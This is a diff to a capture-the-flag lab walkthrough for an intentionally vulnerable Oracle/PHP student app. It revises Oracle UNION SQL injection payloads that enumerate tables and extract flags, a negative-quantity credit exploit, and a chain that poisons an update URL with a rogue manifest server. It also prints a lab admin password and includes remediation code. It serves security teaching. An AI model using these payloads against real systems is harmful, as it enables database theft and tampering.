@@ -47,38 +47,35 @@ To challenge automated vulnerability scanners and enforce deep analytical reason
 
 ### Step 1 – Confirming the Injection Point
 
-Send single-quote test characters to observe server handling:
+Send a single quote to observe how the server handles it:
 ```http
 GET /search.php?q=' HTTP/1.1
 ```
-* **Response:** Returns `"Search failed. Please check your input."` (Database exceptions are caught, but indicate syntax failure).
+* **Response:** `"Search failed. Please check your input."` — the unbalanced quote breaks the SQL, confirming the input reaches the query. (Oracle exceptions are caught, so no stack trace leaks.)
 
-Verify boolean reflection:
+The query wraps both `LIKE` conditions in parentheses:
+`... WHERE (full_name LIKE '%<q>%' OR major LIKE '%<q>%') AND hidden_marker = 'NORMAL' AND ROWNUM <= 5`,
+so a working payload closes the string **and** the parenthesis (`%')`) and comments out the rest (`--`). Confirm the breakout executes cleanly with a `UNION` that returns a constant row:
 ```http
-GET /search.php?q=Software' AND '1'='1 HTTP/1.1
+GET /search.php?q=zzz%') UNION SELECT NULL,NULL,NULL FROM DUAL-- HTTP/1.1
 ```
-* **Response:** Returns valid student results matching `"Software"`.
-
-```http
-GET /search.php?q=Software' AND '1'='2 HTTP/1.1
-```
-* **Response:** Returns zero results. Boolean condition is reflected in SQL execution.
+* **Response:** no error. The injected `UNION` runs, so the breakout and the column count are correct (see Step 2).
 
 ---
 
 ### Step 2 – Determining Column Count & Types
 
-Oracle requires strict data-type alignment in `UNION SELECT` operations and requires a table reference (typically `FROM DUAL`).
+Oracle requires strict data-type alignment in `UNION SELECT` operations and requires a table reference (typically `FROM DUAL`). Keep the `%')...--` breakout from Step 1.
 
 Test column count using `NULL` placeholders:
 ```sql
-' UNION SELECT NULL,NULL,NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT NULL,NULL,NULL FROM DUAL--
 ```
-* Three `NULL` values return without error, establishing that the underlying query selects exactly **3 columns**.
+* Three `NULL` values return without `ORA-01789`, establishing that the underlying query selects exactly **3 columns**.
 
 Determine column data types:
 ```sql
-' UNION SELECT 1,'test',NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,'test',NULL FROM DUAL--
 ```
 * Returns valid row:
   * Column 1: `NUMBER` (maps to `student_id`)
@@ -91,21 +88,21 @@ Determine column data types:
 
 Extract the current database schema user:
 ```sql
-' UNION SELECT 1,USER,NULL FROM DUAL WHERE '1'='1
+zzz%') UNION SELECT 1,USER,NULL FROM DUAL--
 ```
 * **Result:** `DBS401_USER`
 
 Enumerate application tables using `USER_TABLES` and `ROWNUM`:
 ```sql
-' UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES WHERE ROWNUM<=5 AND '1'='1
+zzz%') UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES WHERE ROWNUM<=5--
 ```
 * **Discovered Tables:** `USERS`, `STUDENTS`, `COURSES`, `ENROLLMENTS`, `AUDIT_LOGS`
 
 Filter known tables using `NOT IN` to locate sensitive tables:
 ```sql
-' UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES 
+zzz%') UNION SELECT ROWNUM,table_name,NULL FROM USER_TABLES
 WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS')
-  AND ROWNUM<=5 AND '1'='1
+  AND ROWNUM<=10--
 ```
 * **Discovered Tables:** `FLAGS`, `ADMIN_SECRETS`, `CONFIG_STORE`, `FAKE_FLAGS`, `SYSTEM_HINTS`, `FLAG_ARCHIVE`
 
@@ -116,7 +113,7 @@ WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS'
 ### Step 4 – Extracting Flag Part A from `FLAGS` (Hex Encoded)
 
 ```sql
-' UNION SELECT 1,flag_part,flag_code FROM FLAGS WHERE flag_code='FL1_PART_A' AND is_active=1 AND ROWNUM=1 AND '1'='1
+zzz%') UNION SELECT 1,flag_part,flag_code FROM FLAGS WHERE flag_code='FL1_PART_A' AND is_active=1--
 ```
 * **Raw Value:** `4442533430317B53514C5F`
 * **Decoding (Hex to ASCII):**  
@@ -127,11 +124,11 @@ WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS'
 ### Step 5 – Extracting Flag Part B from `AUDIT_LOGS` (Reversed String)
 
 ```sql
-' UNION SELECT log_id,metadata_note,action FROM AUDIT_LOGS WHERE action='SYSTEM_AUDIT_CHECK' AND ROWNUM=1 AND '1'='1
+zzz%') UNION SELECT log_id,metadata_note,action FROM AUDIT_LOGS WHERE action='SYSTEM_AUDIT_CHECK'--
 ```
 * **Raw JSON String:**
   ```json
-  {"sys_version":"v2.1","fragment":"_n01tc3jn1","note":"reverse_for_context","checksum":"a9f2"}
+  {"sys_version":"v2.1","fragment":"_n01tc3jn1","note":"reverse_for_context","ref":"FLAG_COMPONENT_B"}
   ```
 * **Decoding (String Reversal):**  
   `_n01tc3jn1` → **`1nj3ct10n_`**
@@ -141,7 +138,7 @@ WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS'
 ### Step 6 – Extracting Flag Part C from `CONFIG_STORE` (Base64 Encoded)
 
 ```sql
-' UNION SELECT 1,config_value,config_key FROM CONFIG_STORE WHERE config_key='sys_alpha_marker' AND '1'='1
+zzz%') UNION SELECT 1,config_value,config_key FROM CONFIG_STORE WHERE config_key='sys_alpha_marker'--
 ```
 * **Raw Value:** `MHI0Y2wzIX0=`
 * **Decoding (Base64 Decode):**  
@@ -166,12 +163,17 @@ FLAG 1:                 DBS401{SQL_1nj3ct10n_0r4cl3!}
 ### Remediation & Patch
 
 ```php
-// Vulnerable Implementation (Direct Concatenation):
-$sql = "SELECT student_id, full_name, major FROM STUDENTS WHERE LOWER(full_name) LIKE '%" . $keyword . "%'";
+// Vulnerable implementation (direct concatenation). Both LIKE clauses are
+// wrapped in parentheses, which is why the breakout needs "%')" to escape:
+$sql = "SELECT student_id, full_name, major FROM STUDENTS
+        WHERE (full_name LIKE '%" . $keyword . "%' OR major LIKE '%" . $keyword . "%')
+          AND hidden_marker = 'NORMAL' AND ROWNUM <= 5";
 
-// Secure Implementation (Parameterized Query with Bind Variables):
-$param = '%' . strtolower($keyword) . '%';
-$sql   = "SELECT student_id, full_name, major FROM STUDENTS WHERE LOWER(full_name) LIKE :kw";
+// Secure implementation (parameterized query with a bind variable):
+$param = '%' . $keyword . '%';
+$sql   = "SELECT student_id, full_name, major FROM STUDENTS
+          WHERE (full_name LIKE :kw OR major LIKE :kw)
+            AND hidden_marker = 'NORMAL' AND ROWNUM <= 5";
 $stmt  = oci_parse($conn, $sql);
 oci_bind_by_name($stmt, ':kw', $param);
 oci_execute($stmt);
@@ -224,7 +226,7 @@ curl -s -X POST "http://127.0.0.1/dbs401-oracle-app/store.php" \
      -d "buy=1&quantity=-20000"
 ```
 
-* **Server Response:** `"Purchase successful! 2,000,000 credits added back to your balance."`
+* **Server Response:** `"Order processed. Credits adjusted by 2,000,000."` (the negative-quantity branch in `store.php`).
 * Student credits now exceed **2,000,000 Credits**.
 
 ---
@@ -257,8 +259,8 @@ if ($credits >= $cost) {
 }
 
 // Secure Implementation (Strict Server-Side Positive Boundary):
-if ($qty <= 0 || $qty > 100) {
-    $msg = "Invalid purchase quantity. Quantity must be between 1 and 100.";
+if ($qty <= 0) {
+    $msg = "Quantity must be a positive number.";
 } elseif ($credits < $cost) {
     $msg = "Insufficient credits for this transaction.";
 } else {
@@ -284,10 +286,15 @@ if ($qty <= 0 || $qty > 100) {
 
 ### Step 1 – Reconnaissance via SQL Injection
 
-Utilize the SQL injection in `search.php` to inspect the `CONFIG_STORE` table:
+Use the `search.php` injection to read `CONFIG_STORE`. The DDL blacklist rejects the literal word `UPDATE`, so enumerate the non-public rows instead of naming `update_url` directly:
 
 ```sql
-' UNION SELECT 1,config_key,config_value FROM CONFIG_STORE WHERE config_key IN ('update_url','app_version') AND '1'='1
+zzz%') UNION SELECT 1,config_key,config_value FROM CONFIG_STORE WHERE is_public=0--
+```
+
+Then read the running version (a public row):
+```sql
+zzz%') UNION SELECT 1,config_value,config_key FROM CONFIG_STORE WHERE config_key='app_version'--
 ```
 
 * **Discovered Configuration:**
@@ -310,7 +317,7 @@ As a result, regular students can overwrite `CONFIG_STORE.update_url`.
 
 The exploit requires an external HTTP server serving a poisoned `manifest.json`. The manifest must supply the **first hex half** of Flag 3, which `admin.php` will combine with its server-side secret suffix `FLAG3_LOCAL_HEX_SUFFIX`.
 
-Create the malicious manifest on the attacker host:
+Port 8081 on the target is already taken by the lab's **baseline** partner server, which reports version `3.0.5` (below `APP_VERSION`, so pointing the lab back at it never triggers an update). Serve the rogue manifest from a different port the target can reach, e.g. **9000**:
 ```bash
 mkdir -p /tmp/fake_partner
 cat > /tmp/fake_partner/manifest.json << 'EOF'
@@ -322,21 +329,31 @@ cat > /tmp/fake_partner/manifest.json << 'EOF'
 }
 EOF
 
-# Start lightweight HTTP listener on port 8081
+# Start a lightweight HTTP listener on port 9000
 cd /tmp/fake_partner
-python3 -m http.server 8081 --bind 0.0.0.0
+python3 -m http.server 9000 --bind 0.0.0.0
 ```
+
+> With `RANDOMIZE_FLAGS=1` the first hex half differs per instance. Read the current value from the baseline manifest (`curl http://<target>:8081/manifest.json`) and copy its `flag_part` into the rogue manifest. `tools/exploit_flag3_local.py` does this automatically.
 
 ---
 
 ### Step 4 – Poisoning `update_url` via `partner_config.php`
 
-Authenticate as `student1` and submit a POST request to update the manifest URL:
+Authenticate as `student1` and point `update_url` at the rogue manifest.
 
+On a VM (attacker server on the same host as the target):
 ```bash
 curl -s -X POST "http://127.0.0.1/dbs401-oracle-app/partner_config.php" \
      -b "DBS401_SESSION=<STUDENT_COOKIE>" \
-     -d "manifest_url=http://127.0.0.1:8081/manifest.json"
+     --data-urlencode "manifest_url=http://127.0.0.1:9000/manifest.json"
+```
+
+On Docker the target runs in a container, so reach the host via `host.docker.internal` (mapped by `extra_hosts` in `docker-compose.yml`) and use the mapped web port `8080`:
+```bash
+curl -s -X POST "http://127.0.0.1:8080/dbs401-oracle-app/partner_config.php" \
+     -b "DBS401_SESSION=<STUDENT_COOKIE>" \
+     --data-urlencode "manifest_url=http://host.docker.internal:9000/manifest.json"
 ```
 
 * **Server Response:** `"Partner manifest URL updated successfully."`
@@ -345,7 +362,7 @@ curl -s -X POST "http://127.0.0.1/dbs401-oracle-app/partner_config.php" \
 
 ### Step 5 – Triggering Update Processing as Administrator
 
-Authenticate as `admin` (`Admin@DBS401!2024`) and trigger the update mechanism:
+Authenticate as `admin` (`Admin@DBS401!2024`) and trigger the update mechanism (use port `8080` on Docker):
 
 ```bash
 curl -s "http://127.0.0.1/dbs401-oracle-app/admin.php?check_updates=1" \
@@ -353,8 +370,8 @@ curl -s "http://127.0.0.1/dbs401-oracle-app/admin.php?check_updates=1" \
 ```
 
 **Internal Server Execution Flow:**
-1. `admin.php` queries `CONFIG_STORE.update_url`.
-2. Server issues HTTP GET request to `http://127.0.0.1:8081/manifest.json`.
+1. `admin.php` queries `CONFIG_STORE.update_url` (now the rogue URL).
+2. Server issues an HTTP GET request to the rogue manifest.
 3. Verifies that `manifest.version` (`9.9.9`) > `APP_VERSION` (`3.1.0`).
 4. Reads `manifest.flag_part` (`4442533430317b3575707031795f436834`).
 5. Concatenates with server-side constant `FLAG3_LOCAL_HEX_SUFFIX`:
@@ -518,7 +535,7 @@ injected SQL only gets the caller's privileges. `dbs401_user` cannot read
 | **10** | Unlocked "Exam Leak 2024" card revealing Flag 2. |
 | **11** | Reconnaissance query extracting `update_url` and `app_version` from `CONFIG_STORE`. |
 | **12** | Direct access to `partner_config.php` via standard `student1` session. |
-| **13** | Successful redirection of `update_url` to attacker HTTP server on port 8081. |
+| **13** | Successful redirection of `update_url` to attacker HTTP server on port 9000. |
 | **14** | Triggering `admin.php?check_updates=1` resulting in complete Flag 3 disclosure. |
 | **15** | Demonstration of hardened defense mechanisms in `secure_versions/`. |
 
